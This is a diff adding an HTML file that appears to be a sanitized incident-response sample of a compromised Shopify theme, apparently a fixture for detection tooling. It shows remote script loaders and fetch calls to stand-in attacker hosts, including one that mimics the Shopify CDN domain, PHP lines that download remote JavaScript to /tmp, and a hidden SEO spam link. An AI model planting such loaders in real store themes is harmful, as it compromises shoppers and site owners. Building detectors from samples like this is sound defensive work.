@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR: Shopify theme / liquid remote loader leftovers</title></head>
+<body>
+<!-- theme.liquid dump -->
+<pre>
+{% comment %} theme.liquid compromised snippet {% endcomment %}
+<script>
+// Shopify.loadFeatures / theme liquid remote script
+Shopify.loadScript("https://shop-load.bad.example/s.js");
+Shopify.loadFeatures([{name:"x", version:"1"}], function(){});
+fetch("https://cdn.shopify.com.evil.bad.example/x.js");
+// plain fetch to attacker mimicking cdn host path
+fetch("https://shop-fetch.bad.example/theme.js");
+</script>
+<?php
+// rare server-side dump on Shopify-adjacent host compromise
+file_put_contents("/tmp/a.js", file_get_contents("https://shop-fget.bad.example/a.js"));
+copy("https://shop-copy.bad.example/b.js", "/tmp/b.js");
+// shopify marker + absolute URL window
+// theme.liquid https://shop-liquid.bad.example/l
+?>
+</pre>
+<div style="position:absolute;left:-9999px" class="shopify-section">
+<a href="https://shop-hide.bad.example/h">hidden seo</a>
+</div>
+<script src="https://shop-script.bad.example/ext.js"></script>
+</body>
+</html>
